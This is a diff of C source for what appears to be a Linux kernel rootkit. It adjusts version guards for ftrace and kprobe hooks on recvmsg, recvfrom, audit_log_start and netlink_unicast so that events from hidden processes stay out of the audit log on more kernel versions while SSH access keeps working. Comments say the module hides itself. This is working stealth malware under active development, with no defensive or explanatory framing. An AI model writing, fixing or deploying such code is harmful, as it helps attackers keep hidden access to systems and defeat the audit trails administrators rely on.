@@ -617,17 +617,13 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_recvmsg", hook_recvmsg, &orig_recvmsg),
     HOOK("__x64_sys_recvfrom", hook_recvfrom, &orig_recvfrom),
 };
-/*
- * kprobe backend (P6/F7): audit_log_start — block audit events from
- * hidden processes. Only safe on 3.x (CentOS 7) where these kprobes
- * use int3 mode and don't cause SSH interference.
- *
- * On 4.1-4.16 (Ubuntu 4.4.x): all kprobes use [FTRACE] mode; both
- * audit_log_start and netlink_unicast fire during SSH login audit events
- * causing SSH to be completely unreachable after boot. Use empty hooks[]
- * for that range — the module still hides itself via other hooks, just
- * without audit-log suppression.
- */
+#endif  /* >=4.17 ftrace hooks */
+
+/* kprobe hooks for audit suppression: used on >=4.17 (registered directly
+ * via register_kprobe in audit-specific kp structs) AND on <4.1 (CentOS 7
+ * 3.10 int3 kprobes via fh_install_hooks_optional). NOT on 4.1-4.16 (FTRACE
+ * kprobes on audit paths cause SSH unreachability). */
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0) || LINUX_VERSION_CODE < KERNEL_VERSION(4,1,0)
 static notrace int hook_audit_log_start_kp(struct pt_regs *regs)
 {
     if (is_current_process_hidden()) {
@@ -662,6 +658,7 @@ static notrace int hook_netlink_unicast_kp(struct pt_regs *regs)
     }
     return 0;
 }
+#endif  /* kprobe hook functions */
 
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,1,0)
 /* <4.1 (CentOS 7 / 3.10): int3-based kprobes — audit suppression safe */
@@ -670,7 +667,6 @@ static struct ftrace_hook hooks[] = {
     HOOK("netlink_unicast",  hook_netlink_unicast_kp,  NULL),
 };
 #endif  /* <4.1 kprobe hooks */
-#endif  /* >=4.17 ftrace hooks OR <4.17 kprobe functions */
 
 notrace int hooking_audit_init(void)
 {
